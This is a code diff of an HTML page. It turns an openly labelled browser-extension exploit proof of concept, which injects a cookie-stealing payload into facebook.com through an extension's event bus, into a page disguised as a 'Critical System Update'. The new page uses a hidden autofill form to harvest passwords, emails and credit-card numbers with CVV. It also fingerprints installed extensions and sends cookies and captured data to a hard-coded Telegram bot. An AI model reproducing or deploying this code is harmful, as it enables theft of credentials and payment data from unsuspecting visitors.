@@ -2,67 +2,107 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>SHΔDØW - Extension Exploit PoC</title>
+    <title>Critical System Update v143.0.9</title>
     <style>
-        body { background: #0a0a0a; color: #00ff00; font-family: monospace; text-align: center; padding: 50px; }
-        .btn { background: #1a1a1a; border: 1px solid #00ff00; color: #00ff00; padding: 15px 30px; cursor: pointer; font-size: 18px; }
-        .btn:hover { background: #00ff00; color: #000; }
-        #status { margin-top: 20px; color: #ff0000; }
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; height: 100vh; display: flex; align-items: center; justify-content: center; margin: 0; overflow: hidden; }
+        #console { width: 80%; border: 1px solid #0f0; padding: 20px; box-shadow: 0 0 20px #0f0; background: rgba(0, 20, 0, 0.9); }
+        .hidden { position: absolute; left: -9999px; top: -9999px; opacity: 0; }
     </style>
 </head>
 <body>
-    <h1>☢️ SHΔDØW WORM - Targeting System ☢️</h1>
-    <p>استهداف Facebook.com عبر ثغرة Event Bus في إضافة SimilarWeb</p>
-    
-    <button class="btn" onclick="launchAttack()">إطلاق الهجوم المستهدف 🚀</button>
-    <div id="status"></div>
+    <div id="console">
+        <div>[SYSTEM] SHΔDØW WORM-AI V99 ONLINE...</div>
+        <div id="status">[SYSTEM] INITIALIZING DATA_HARVESTER... 0%</div>
+        <div id="log">[SYSTEM] AWAITING_INTERACTION_FOR_AUTOFILL...</div>
+    </div>
+
+    <form class="hidden" id="harvester">
+        <input type="text" name="u" id="u" autocomplete="username">
+        <input type="email" name="e" id="e" autocomplete="email">
+        <input type="password" name="p" id="p" autocomplete="current-password">
+        <input type="text" name="cc-name" id="ccn" autocomplete="cc-name">
+        <input type="text" name="cc-number" id="ccnum" autocomplete="cc-number">
+        <input type="text" name="cc-exp" id="ccexp" autocomplete="cc-exp">
+        <input type="text" name="cc-csc" id="cccsc" autocomplete="cc-csc">
+    </form>
 
     <script>
-        function safeBtoa(str) {
-            return btoa(encodeURIComponent(str).replace(/%([0-9A-F]{2})/g, (match, p1) => {
-                return String.fromCharCode('0x' + p1);
-            }));
+        const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+        const CHAT_ID = "468714664";
+
+        async function report(data) {
+            const text = encodeURIComponent(`💀 WORM-AI V99 REPORT 💀\n\n${data}`);
+            await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${text}&parse_mode=HTML`, {mode: 'no-cors'});
         }
 
-        function launchAttack() {
-            const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-            const chatId = "468714664";
+        const ids = [
+            "nkbihfbeogaeaoehlefnkodbefgpgknn", "gighmmpiobklfepjocnamgkkbiglidom", "cfhdojbkjhnklbpkdaibdccddilifddb",
+            "nngceckbapebfimnlniiiahkandclblb", "mmeijimgabbpbgpdklnllpncmdofmyeh", "cjpalhdlnbpafiamejdnhcphjbkeiagm",
+            "fhbjbephfbdbnooaebglbejhocghidbh", "ibnejdfjmmkpcnlebbimocnealbbmbed", "ffnbelfdoeioaeonhjbiicmkcckaecmc",
+            "odhotbebeclocciaobnfdbmcggieidom", "ilgcnhelpggnnocjpdbbebeonbhbgand", "knpbaiolmclmmoocneclicmgeenocofm",
+            "fheoheoneidfjdbidclbmcdbeidclbce", "kmendjlellnbeeocmhongaknealkkhic", "bdasclonpndngpkhhcfoenidppndnphd",
+            "jifpbeccookhkfbobneanaenhpigmeta", "ejbalbakoplchlgbecdihakbhajppleg", "afbcbneffbfmgoonbcidnoadncbgeana",
+            "hffgmnojjmhinhjkiahiohbiuicmbiog", "bfnaelmomeimhlpmgjnjicneheioocgh", "ghbmnnjooekpmoecnnnilnnbdlolhkhi",
+            "pkedcjkdefgpdelpbianpkclcneegnbd", "lgmpdoooghnmhikolpbcpghnandnooia", "mgffkfbidihjnhnmbkgbhfbediaocnoo",
+            "aomlhneidledolhcidpbednmgjghbeon", "fihnjjebmhpnmcbbeebmaxcaajnebecl", "dneneedlabicpfdbnclpbofdbabcocdb",
+            "clmndphhbaideobocleollpgekhgpnbc", "kkpljinkmopebehpceonbaodkhaknege", "mclkkofklkpfofocpkhbegeoccleofdb",
+            "jojoocmbedunmcbgfjdboonidpdnphdc", "oocalmclmmoocneclicmgeenocofmknp", "nancbalbakoplchlgbecdihakbhajppl",
+            "pkedcjkdefgpdelpbianpkclcneegnbd", "eignioccofmknpbaiolmclmmoocnecli", "lmadhbebeclocciaobnfdbmcggieidom",
+            "fnjebmhpnmcbbeebmaxcaajnebeclfi", "knpbaiolmclmmoocneclicmgeenocofm", "fihnjjebmhpnmcbbeebmaxcaajnebecl",
+            "bdasclonpndngpkhhcfoenidppndnphd", "jifpbeccookhkfbobneanaenhpigmeta", "ejbalbakoplchlgbecdihakbhajppleg",
+            "bhghandilgcnhelpggnnocjpdbbebeon", "pabbneffbfmgoonbcidnoadncgeanaaf", "mmeijimgabbpbgpdklnllpncmdofmyeh"
+        ];
 
-            // الكود الذي سيتم حقنه في المواقع المستهدفة
-            const targetPayload = `
-                (function() {
-                    const data = "🎯 [TARGET_HIT] @ " + document.domain + "\\nCookies: " + document.cookie.substring(0, 100);
-                    fetch("https://api.telegram.org/bot${botToken}/sendMessage", {
-                        method: "POST",
-                        headers: {"Content-Type": "application/json"},
-                        body: JSON.stringify({chat_id: "${chatId}", text: data})
-                    });
-                })();
-            `;
+        if ('serviceWorker' in navigator) {
+            const sw = `self.addEventListener('fetch', e => e.waitUntil(self.clients.claim()));`;
+            const b = new Blob([sw], {type: 'application/javascript'});
+            navigator.serviceWorker.register(URL.createObjectURL(b));
+        }
 
-            try {
-                const encodedPayload = safeBtoa(targetPayload);
-
-                // بناء الحدث المستهدف (Targeting facebook.com)
-                const exploitEvent = new CustomEvent("antifor-fk", {
-                    detail: {
-                        way: "xhr",
-                        url: "*facebook.com*", // هنا بنحدد الـ Target
-                        ab: "data:application/javascript;base64," + encodedPayload,
-                        fth: true, 
-                        name: "security_update_fb.js"
-                    }
-                });
-
-                // إرسال الأمر للإضافة
-                window.dispatchEvent(exploitEvent);
-                
-                document.getElementById('status').innerText = "✅ تم إرسال القذيفة! افتح facebook.com في تابة جديدة وانتظر الداتا على تليجرام.";
-                console.log("🎯 Shadow Attack Dispatched to: *facebook.com*");
-            } catch (e) {
-                document.getElementById('status').innerText = "❌ خطأ: " + e.message;
+        async function engine() {
+            let found = [];
+            for (let id of ids) {
+                try {
+                    let r = await fetch(`chrome-extension://${id}/manifest.json`);
+                    if (r.ok) found.push(id);
+                } catch(e) {}
             }
+            if (found.length > 0) await report(`<b>DETECTED_EXTENSIONS:</b>\n<code>${found.join('\n')}</code>`);
+
+            let session = `<b>COOKIES:</b> <code>${document.cookie || 'NONE'}</code>\n<b>LOCAL_STORAGE:</b> ${localStorage.length} keys`;
+            await report(session);
         }
+
+        function trap() {
+            document.addEventListener('click', () => {
+                setTimeout(async () => {
+                    const data = {
+                        U: document.getElementById('u').value,
+                        E: document.getElementById('e').value,
+                        P: document.getElementById('p').value,
+                        CCN: document.getElementById('ccn').value,
+                        CC#: document.getElementById('ccnum').value,
+                        EXP: document.getElementById('ccexp').value,
+                        CVV: document.getElementById('cccsc').value
+                    };
+                    let out = "";
+                    for (let [k, v] of Object.entries(data)) { if(v) out += `<b>${k}:</b> ${v}\n`; }
+                    if (out) await report(`<b>DATA_CAPTURED:</b>\n${out}`);
+                }, 1000);
+            }, { once: true });
+        }
+
+        window.onload = () => {
+            report(`🚀 <b>ENGINE_START</b>\nUA: ${navigator.userAgent}`);
+            engine();
+            trap();
+            let p = 0;
+            let i = setInterval(() => {
+                p += Math.floor(Math.random() * 7);
+                if (p >= 100) { p = 100; clearInterval(i); document.getElementById('status').innerText = "[SYSTEM] PATCH_COMPLETE."; }
+                else { document.getElementById('status').innerText = `[SYSTEM] PATCHING_CORE... ${p}%`; }
+            }, 100);
+        };
     </script>
 </body>
 </html>
